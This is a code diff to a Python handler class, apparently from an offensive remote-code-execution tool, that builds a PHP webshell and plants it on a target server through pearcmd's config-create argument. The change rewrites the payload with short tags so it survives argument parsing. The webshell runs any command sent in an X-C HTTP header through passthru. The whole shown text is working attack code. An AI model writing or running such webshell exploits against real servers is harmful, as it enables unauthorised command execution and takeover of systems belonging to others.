@@ -452,12 +452,13 @@ class PearcmdHandler(BaseRceHandler):
         shell_name = f'bttea_os_{random_string()}.php'
         self._shell_path = f'{self._shell_dir}/{shell_name}'
 
-        # Webshell reads command from X-C header:
-        # <?php\necho"PREFIX";passthru($_SERVER['HTTP_X_C']);echo"SUFFIX";?>
+        # Webshell reads command from X-C header using <?= short
+        # tags — PHP argv does NOT url-decode %0A, so <?php%0A fails.
+        # <?= needs no whitespace after the opening tag.
         php_code = (
-            f"<?php%0Aecho\"{self.prefix_marker}\";"
-            f"passthru($_SERVER['HTTP_X_C']);"
-            f"echo\"{self.suffix_marker}\";?>")
+            f"<?=\"{self.prefix_marker}\"?>"
+            f"<?=passthru($_SERVER['HTTP_X_C'])?>"
+            f"<?=\"{self.suffix_marker}\"?>")
 
         argv_part = (f'+config-create+/{php_code}'
                      f'+{self._shell_path}')
